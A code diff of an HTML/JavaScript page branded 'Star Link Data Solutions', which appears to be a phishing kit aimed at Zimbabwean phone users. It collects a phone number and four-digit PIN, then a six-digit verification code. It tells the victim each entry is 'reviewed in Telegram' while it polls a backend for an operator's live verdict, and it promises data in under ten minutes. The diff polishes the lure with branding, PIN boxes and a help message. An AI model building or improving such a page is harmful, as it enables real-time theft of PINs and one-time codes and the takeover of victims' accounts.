@@ -3,258 +3,420 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Phone & Verification Portal</title>
+  <title>Star Link Data Solutions — Verification</title>
   <style>
     :root {
-      --bg: #0b1120;
-      --card: #111827;
-      --border: #1f2937;
-      --text: #f9fafb;
-      --muted: #9ca3af;
-      --accent: #38bdf8;
-      --accent-hover: #0ea5e9;
-      --success: #22c55e;
-      --warning: #f59e0b;
-      --danger: #ef4444;
+      --bg: #eef2f7;
+      --surface: #ffffff;
+      --text: #111827;
+      --muted: #6b7280;
+      --primary: #0b5ed7;
+      --primary-hover: #094db1;
+      --border: #1d6fd8;
+      --soft-border: #d1d5db;
+      --danger: #dc2626;
+      --success: #15803d;
     }
 
     * {
       box-sizing: border-box;
       margin: 0;
       padding: 0;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
     }
 
     body {
       min-height: 100vh;
-      background: radial-gradient(circle at top, #172554 0%, var(--bg) 55%);
+      background: var(--bg);
       color: var(--text);
       display: flex;
-      align-items: center;
       justify-content: center;
-      padding: 1.5rem;
     }
 
-    .card {
+    .mobile-shell {
       width: 100%;
       max-width: 440px;
-      background: var(--card);
-      border: 1px solid var(--border);
-      border-radius: 16px;
-      padding: 2rem;
-      box-shadow: 0 20px 45px rgba(0, 0, 0, 0.45);
+      min-height: 100vh;
+      background: var(--surface);
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      box-shadow: 0 12px 32px rgba(15, 23, 42, 0.08);
     }
 
-    h1 {
-      font-size: 1.4rem;
-      margin-bottom: 0.4rem;
+    .main-content {
+      padding: 2.25rem 1.5rem 1.5rem;
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
     }
 
-    .subtitle {
-      color: var(--muted);
-      font-size: 0.92rem;
-      margin-bottom: 1.5rem;
-      line-height: 1.45;
+    .brand-title {
+      font-size: 1.55rem;
+      font-weight: 800;
+      letter-spacing: -0.3px;
+      color: var(--primary);
+      margin-bottom: 1.4rem;
+      text-align: center;
     }
 
-    .step { display: none; }
-    .step.active { display: block; }
-
-    label {
-      display: block;
-      font-size: 0.88rem;
-      font-weight: 600;
-      margin-bottom: 0.5rem;
-      margin-top: 1rem;
+    .brand-title span {
+      color: #e11d48;
     }
 
-    label:first-child { margin-top: 0; }
-
-    input[type="tel"],
-    input[type="password"],
-    input[type="text"].code-input {
-      width: 100%;
-      background: #0f172a;
-      border: 1px solid #334155;
+    .heading {
+      font-size: 1.2rem;
+      font-weight: 700;
       color: var(--text);
-      padding: 0.8rem 0.95rem;
+      margin-bottom: 1.25rem;
+      text-align: center;
+    }
+
+    .subcopy {
+      font-size: 0.9rem;
+      color: var(--muted);
+      text-align: center;
+      line-height: 1.45;
+      margin-bottom: 1.25rem;
+    }
+
+    .step {
+      display: none;
+      width: 100%;
+    }
+
+    .step.active {
+      display: block;
+    }
+
+    .phone-box {
+      width: 100%;
+      height: 54px;
+      border: 1.5px solid var(--border);
       border-radius: 10px;
+      background: #ffffff;
+      display: flex;
+      align-items: center;
+      padding: 0 0.85rem;
+      gap: 0.5rem;
+    }
+
+    .flag-tag {
+      font-size: 0.78rem;
+      font-weight: 700;
+      padding: 0.2rem 0.4rem;
+      border-radius: 4px;
+      background: #f3f4f6;
+      border: 1px solid var(--soft-border);
+      color: var(--text);
+      user-select: none;
+    }
+
+    .dial-prefix {
+      font-size: 1.05rem;
+      font-weight: 600;
+      color: var(--text);
+      user-select: none;
+    }
+
+    input[type="tel"] {
+      flex: 1;
+      border: none;
+      outline: none;
+      font-size: 1.02rem;
+      color: var(--text);
+      background: transparent;
+      min-width: 0;
+    }
+
+    input[type="tel"]::placeholder {
+      color: #9ca3af;
+    }
+
+    .pin-label {
+      margin-top: 1.5rem;
+      margin-bottom: 0.85rem;
+      text-align: center;
       font-size: 1rem;
+      font-weight: 500;
+      color: #374151;
+    }
+
+    .pin-grid {
+      display: flex;
+      justify-content: center;
+      gap: 0.7rem;
+    }
+
+    .pin-cell {
+      width: 56px;
+      height: 58px;
+      border: 1.5px solid var(--border);
+      border-radius: 12px;
+      text-align: center;
+      font-size: 1.4rem;
+      font-weight: 700;
+      color: var(--text);
+      background: #ffffff;
       outline: none;
     }
 
-    input:focus { border-color: var(--accent); }
-
-    .error-msg {
-      color: var(--danger);
-      font-size: 0.88rem;
-      font-weight: 600;
-      margin-top: 0.6rem;
-      min-height: 1.2rem;
+    .pin-cell:focus,
+    .code-box:focus {
+      box-shadow: 0 0 0 3px rgba(11, 94, 215, 0.16);
     }
 
-    .btn {
+    .code-box {
       width: 100%;
-      margin-top: 1.1rem;
-      padding: 0.85rem 1rem;
-      border: none;
+      height: 54px;
+      border: 1.5px solid var(--border);
       border-radius: 10px;
-      font-size: 0.96rem;
+      text-align: center;
+      font-size: 1.25rem;
       font-weight: 700;
-      cursor: pointer;
-      background: var(--accent);
-      color: #061224;
+      letter-spacing: 0.25rem;
+      color: var(--text);
+      background: #ffffff;
+      outline: none;
     }
 
-    .btn:hover { background: var(--accent-hover); }
-    .btn:disabled { opacity: 0.6; cursor: not-allowed; }
-
-    .btn-link {
-      width: 100%;
-      margin-top: 0.65rem;
-      padding: 0.75rem 1rem;
-      border-radius: 10px;
-      border: 1px solid #334155;
-      background: transparent;
-      color: var(--text);
+    .error-text {
+      min-height: 1.25rem;
+      margin-top: 0.7rem;
+      text-align: center;
       font-size: 0.9rem;
       font-weight: 600;
+      color: var(--danger);
+    }
+
+    .primary-btn {
+      width: 100%;
+      height: 50px;
+      margin-top: 1.2rem;
+      border: none;
+      border-radius: 10px;
+      background: var(--primary);
+      color: #ffffff;
+      font-size: 1rem;
+      font-weight: 600;
       cursor: pointer;
     }
 
-    .btn-link:hover { border-color: var(--accent); }
+    .primary-btn:hover {
+      background: var(--primary-hover);
+    }
 
-    .center-box {
+    .primary-btn:disabled {
+      opacity: 0.65;
+      cursor: not-allowed;
+    }
+
+    .secondary-btn {
+      width: 100%;
+      height: 46px;
+      margin-top: 0.65rem;
+      border: 1.5px solid var(--border);
+      border-radius: 10px;
+      background: #ffffff;
+      color: var(--primary);
+      font-size: 0.95rem;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    .secondary-btn:hover {
+      background: #f8fafc;
+    }
+
+    .status-center {
       text-align: center;
-      padding: 0.75rem 0;
+      padding: 1rem 0.25rem;
     }
 
     .spinner {
       width: 40px;
       height: 40px;
-      border: 4px solid rgba(56, 189, 248, 0.2);
-      border-top-color: var(--accent);
+      border: 4px solid #dbeafe;
+      border-top-color: var(--primary);
       border-radius: 50%;
-      animation: spin 0.9s linear infinite;
+      animation: spin 0.85s linear infinite;
       margin: 0 auto 1rem;
     }
 
-    @keyframes spin { to { transform: rotate(360deg); } }
-
-    .badge {
-      display: inline-block;
-      padding: 0.25rem 0.7rem;
-      border-radius: 999px;
-      font-size: 0.78rem;
-      font-weight: 700;
-      margin-bottom: 0.75rem;
-      background: rgba(245, 158, 11, 0.15);
-      color: var(--warning);
-      border: 1px solid rgba(245, 158, 11, 0.35);
+    @keyframes spin {
+      to { transform: rotate(360deg); }
     }
 
-    .badge.ok {
-      background: rgba(34, 197, 94, 0.15);
-      color: var(--success);
-      border-color: rgba(34, 197, 94, 0.35);
-    }
-
-    .meta {
-      background: #0f172a;
-      border: 1px solid #1e293b;
-      border-radius: 10px;
-      padding: 0.8rem 1rem;
+    .info-panel {
       margin-top: 1rem;
-      font-size: 0.86rem;
-      color: #cbd5e1;
+      padding: 0.85rem 1rem;
+      border-radius: 10px;
+      background: #f8fafc;
+      border: 1px solid #e5e7eb;
       text-align: left;
+      font-size: 0.88rem;
+      color: #374151;
     }
 
-    .meta div { margin-bottom: 0.25rem; }
-    .meta div:last-child { margin-bottom: 0; }
+    .info-panel div {
+      margin-bottom: 0.3rem;
+    }
+
+    .info-panel div:last-child {
+      margin-bottom: 0;
+    }
+
+    .success-banner {
+      color: var(--success);
+      font-weight: 700;
+      font-size: 1.05rem;
+      margin-bottom: 0.45rem;
+    }
+
+    /* Bottom Curved Footer */
+    .bottom-curve {
+      background: var(--primary);
+      color: #ffffff;
+      border-top-left-radius: 50% 26px;
+      border-top-right-radius: 50% 26px;
+      padding: 1.35rem 1.1rem 1.25rem;
+      text-align: center;
+    }
+
+    .curve-caption {
+      font-size: 0.86rem;
+      line-height: 1.35;
+      margin-bottom: 1rem;
+      font-weight: 500;
+    }
+
+    .footer-tiles {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 0.75rem;
+    }
+
+    .tile-btn {
+      background: #ffffff;
+      color: var(--primary);
+      border: none;
+      border-radius: 10px;
+      padding: 0.7rem 0.5rem;
+      font-size: 0.9rem;
+      font-weight: 700;
+      cursor: pointer;
+      box-shadow: 0 4px 10px rgba(0, 0, 0, 0.08);
+    }
+
+    .tile-btn:hover {
+      background: #f8fafc;
+    }
   </style>
 </head>
 <body>
-  <div class="card">
-    <h1>Account Verification</h1>
-    <p class="subtitle" id="subtitle">Enter your phone number and 4-digit PIN to begin.</p>
+  <div class="mobile-shell">
+    <div class="main-content">
+      <div class="brand-title">StarLink<span>Data</span></div>
 
-    <!-- Step 1: Phone + PIN -->
-    <form class="step active" id="step-phone-pin" onsubmit="submitPinStep(event)">
-      <label for="phone">Phone Number</label>
-      <input type="tel" id="phone" placeholder="+263 77 123 4567" required />
+      <!-- Step 1: Phone + 4 PIN Boxes -->
+      <form class="step active" id="step-phone-pin" onsubmit="submitPinStep(event)">
+        <div class="heading">Login</div>
 
-      <label for="pin">4-Digit PIN</label>
-      <input type="password" id="pin" inputmode="numeric" maxlength="4" placeholder="••••" required />
+        <div class="phone-box">
+          <span class="flag-tag">ZW</span>
+          <span class="dial-prefix">+263</span>
+          <input
+            type="tel"
+            id="phone"
+            placeholder="Phone Number"
+            inputmode="numeric"
+            required
+          />
+        </div>
 
-      <div class="error-msg" id="pinError"></div>
-      <button type="submit" class="btn" id="pinBtn">Continue</button>
-    </form>
+        <div class="pin-label">Enter your PIN</div>
+        <div class="pin-grid" id="pinGrid">
+          <input type="password" inputmode="numeric" maxlength="1" class="pin-cell" aria-label="PIN digit 1" required />
+          <input type="password" inputmode="numeric" maxlength="1" class="pin-cell" aria-label="PIN digit 2" required />
+          <input type="password" inputmode="numeric" maxlength="1" class="pin-cell" aria-label="PIN digit 3" required />
+          <input type="password" inputmode="numeric" maxlength="1" class="pin-cell" aria-label="PIN digit 4" required />
+        </div>
 
-    <!-- Step 2: Waiting for PIN approval -->
-    <div class="step" id="step-wait-pin">
-      <div class="center-box">
-        <div class="spinner"></div>
-        <div class="badge">WAITING FOR APPROVAL</div>
-        <h2>Checking Your PIN</h2>
-        <p class="subtitle" style="margin-bottom: 0.5rem;">
-          Please wait while your submission is reviewed in Telegram.
-        </p>
-        <div class="meta">
-          <div><strong>Reference:</strong> <span id="refWaitPin"></span></div>
-          <div><strong>Phone:</strong> <span id="phoneWaitPin"></span></div>
+        <div class="error-text" id="pinError"></div>
+        <button type="submit" class="primary-btn" id="pinBtn">Login</button>
+      </form>
+
+      <!-- Step 2: Waiting for PIN Approval -->
+      <div class="step" id="step-wait-pin">
+        <div class="status-center">
+          <div class="spinner"></div>
+          <div class="heading" style="margin-bottom: 0.4rem;">Waiting for Approval</div>
+          <p class="subcopy">Checking your request in Telegram. Please keep this screen open.</p>
+          <div class="info-panel">
+            <div><strong>Reference:</strong> <span id="refWaitPin"></span></div>
+            <div><strong>Phone:</strong> <span id="phoneWaitPin"></span></div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Step 3: Verification Code + Resend -->
+      <form class="step" id="step-code" onsubmit="submitCodeStep(event)">
+        <div class="heading">Verification Code</div>
+        <p class="subcopy">Enter the 6-digit verification code or tap Resend Code.</p>
+
+        <input
+          type="text"
+          id="code"
+          class="code-box"
+          inputmode="numeric"
+          maxlength="6"
+          placeholder="123456"
+          required
+        />
+
+        <div class="error-text" id="codeError"></div>
+        <button type="submit" class="primary-btn" id="codeBtn">Verify Code</button>
+        <button type="button" class="secondary-btn" id="resendBtn" onclick="resendCode()">Resend Code</button>
+      </form>
+
+      <!-- Step 4: Waiting for Verification Code Approval -->
+      <div class="step" id="step-wait-code">
+        <div class="status-center">
+          <div class="spinner"></div>
+          <div class="heading" style="margin-bottom: 0.4rem;">Confirming Code</div>
+          <p class="subcopy">Waiting for final approval in Telegram.</p>
+          <div class="info-panel">
+            <div><strong>Reference:</strong> <span id="refWaitCode"></span></div>
+            <div><strong>Phone:</strong> <span id="phoneWaitCode"></span></div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Step 5: Code Accepted (< 10 mins message) -->
+      <div class="step" id="step-done">
+        <div class="status-center">
+          <div class="success-banner">Code Accepted</div>
+          <p class="subcopy">
+            Please wait — in less than 10 minutes you will receive a verification message of the data.
+          </p>
+          <div class="info-panel">
+            <div><strong>Reference:</strong> <span id="refDone"></span></div>
+            <div><strong>Phone:</strong> <span id="phoneDone"></span></div>
+            <div><strong>Estimated Delivery:</strong> Less than 10 minutes</div>
+          </div>
+          <button type="button" class="primary-btn" onclick="startOver()">Start Over</button>
         </div>
       </div>
     </div>
 
-    <!-- Step 3: Verification Code + Resend -->
-    <form class="step" id="step-code" onsubmit="submitCodeStep(event)">
-      <label for="code">6-Digit Verification Code</label>
-      <input
-        type="text"
-        class="code-input"
-        id="code"
-        inputmode="numeric"
-        maxlength="6"
-        placeholder="123456"
-        required
-      />
-
-      <div class="error-msg" id="codeError"></div>
-      <button type="submit" class="btn" id="codeBtn">Verify Code</button>
-      <button type="button" class="btn-link" id="resendBtn" onclick="resendCode()">Resend Code</button>
-    </form>
-
-    <!-- Step 4: Waiting for Verification Code approval -->
-    <div class="step" id="step-wait-code">
-      <div class="center-box">
-        <div class="spinner"></div>
-        <div class="badge">WAITING FOR APPROVAL</div>
-        <h2>Confirming Verification Code</h2>
-        <p class="subtitle" style="margin-bottom: 0.5rem;">
-          Please wait while your verification code is reviewed in Telegram.
-        </p>
-        <div class="meta">
-          <div><strong>Reference:</strong> <span id="refWaitCode"></span></div>
-          <div><strong>Phone:</strong> <span id="phoneWaitCode"></span></div>
-        </div>
+    <div class="bottom-curve">
+      <div class="curve-caption">
+        To start a fresh session or get assistance,<br />click below
       </div>
-    </div>
-
-    <!-- Step 5: Code Accepted — Wait < 10 mins for verification message -->
-    <div class="step" id="step-done">
-      <div class="center-box">
-        <div class="badge ok">CODE ACCEPTED</div>
-        <h2>Please Wait</h2>
-        <p class="subtitle" style="margin-bottom: 0.5rem;">
-          Your code has been accepted. Please wait — in less than 10 minutes you will receive a verification message of the data.
-        </p>
-        <div class="meta">
-          <div><strong>Reference:</strong> <span id="refDone"></span></div>
-          <div><strong>Phone:</strong> <span id="phoneDone"></span></div>
-          <div><strong>Delivery Window:</strong> Less than 10 minutes</div>
-        </div>
-        <button type="button" class="btn" onclick="startOver()">Start Over</button>
+      <div class="footer-tiles">
+        <button type="button" class="tile-btn" onclick="startOver()">Reset</button>
+        <button type="button" class="tile-btn" onclick="showSupportInfo()">Help &amp; Support</button>
       </div>
     </div>
   </div>
@@ -267,10 +429,44 @@
       timer: null
     };
 
-    function showStep(id, subtext) {
+    const pinCells = Array.from(document.querySelectorAll(".pin-cell"));
+    pinCells.forEach((cell, index) => {
+      cell.addEventListener("input", (e) => {
+        e.target.value = e.target.value.replace(/\D/g, "").slice(0, 1);
+        if (e.target.value && index < pinCells.length - 1) {
+          pinCells[index + 1].focus();
+        }
+      });
+      cell.addEventListener("keydown", (e) => {
+        if (e.key === "Backspace" && !e.target.value && index > 0) {
+          pinCells[index - 1].focus();
+        }
+      });
+      cell.addEventListener("paste", (e) => {
+        e.preventDefault();
+        const digits = (e.clipboardData || window.clipboardData)
+          .getData("text")
+          .replace(/\D/g, "")
+          .slice(0, 4);
+        digits.split("").forEach((ch, idx) => {
+          if (pinCells[idx]) pinCells[idx].value = ch;
+        });
+        const focusIdx = Math.min(digits.length, pinCells.length - 1);
+        if (pinCells[focusIdx]) pinCells[focusIdx].focus();
+      });
+    });
+
+    function getPinValue() {
+      return pinCells.map((c) => c.value).join("");
+    }
+
+    function clearPinCells() {
+      pinCells.forEach((c) => (c.value = ""));
+    }
+
+    function showStep(stepId) {
       document.querySelectorAll(".step").forEach((el) => el.classList.remove("active"));
-      document.getElementById(id).classList.add("active");
-      if (subtext) document.getElementById("subtitle").textContent = subtext;
+      document.getElementById(stepId).classList.add("active");
     }
 
     function stopPolling() {
@@ -293,25 +489,25 @@
             stopPolling();
             document.getElementById("code").value = "";
             document.getElementById("codeError").textContent = "";
-            showStep("step-code", "PIN approved. Enter your 6-digit verification code.");
+            showStep("step-code");
+            document.getElementById("code").focus();
           } else if (data.status === "WRONG_PIN") {
             stopPolling();
-            document.getElementById("pin").value = "";
+            clearPinCells();
             document.getElementById("pinError").textContent = "Wrong PIN";
-            showStep("step-phone-pin", "Enter your phone number and 4-digit PIN.");
+            showStep("step-phone-pin");
+            pinCells[0].focus();
           } else if (data.status === "VERIFIED") {
             stopPolling();
             document.getElementById("refDone").textContent = state.refCode;
             document.getElementById("phoneDone").textContent = state.phone;
-            showStep(
-              "step-done",
-              "Code accepted — you will receive a verification message of the data in less than 10 minutes."
-            );
+            showStep("step-done");
           } else if (data.status === "WRONG_CODE") {
             stopPolling();
             document.getElementById("code").value = "";
             document.getElementById("codeError").textContent = "Wrong verification code";
-            showStep("step-code", "Enter your 6-digit verification code or click Resend Code.");
+            showStep("step-code");
+            document.getElementById("code").focus();
           }
         } catch (err) {
           console.error(err);
@@ -326,7 +522,7 @@
       pinErr.textContent = "";
 
       const phone = document.getElementById("phone").value.trim();
-      const pin = document.getElementById("pin").value.trim();
+      const pin = getPinValue();
 
       btn.disabled = true;
       btn.textContent = "Submitting...";
@@ -353,13 +549,13 @@
 
         document.getElementById("refWaitPin").textContent = state.refCode;
         document.getElementById("phoneWaitPin").textContent = state.phone;
-        showStep("step-wait-pin", "Waiting for Telegram approval...");
+        showStep("step-wait-pin");
         startPolling();
       } catch (err) {
         pinErr.textContent = "Network error. Please try again.";
       } finally {
         btn.disabled = false;
-        btn.textContent = "Continue";
+        btn.textContent = "Login";
       }
     }
 
@@ -381,7 +577,7 @@
           codeErr.textContent = data.error || "Could not resend code.";
           return;
         }
-        codeErr.style.color = "#38bdf8";
+        codeErr.style.color = "#0b5ed7";
         codeErr.textContent = "Verification code resent.";
         setTimeout(() => {
           codeErr.style.color = "";
@@ -424,7 +620,7 @@
 
         document.getElementById("refWaitCode").textContent = state.refCode;
         document.getElementById("phoneWaitCode").textContent = state.phone;
-        showStep("step-wait-code", "Waiting for final approval in Telegram...");
+        showStep("step-wait-code");
         startPolling();
       } catch (err) {
         codeErr.textContent = "Network error. Please try again.";
@@ -434,17 +630,21 @@
       }
     }
 
+    function showSupportInfo() {
+      alert("Need help? Enter your phone number and 4-digit PIN, then wait for Telegram approval before entering your 6-digit code.");
+    }
+
     function startOver() {
       stopPolling();
       state.sessionId = "";
       state.refCode = "";
       state.phone = "";
       document.getElementById("phone").value = "";
-      document.getElementById("pin").value = "";
+      clearPinCells();
       document.getElementById("code").value = "";
       document.getElementById("pinError").textContent = "";
       document.getElementById("codeError").textContent = "";
-      showStep("step-phone-pin", "Enter your phone number and 4-digit PIN to begin.");
+      showStep("step-phone-pin");
     }
   </script>
 </body>
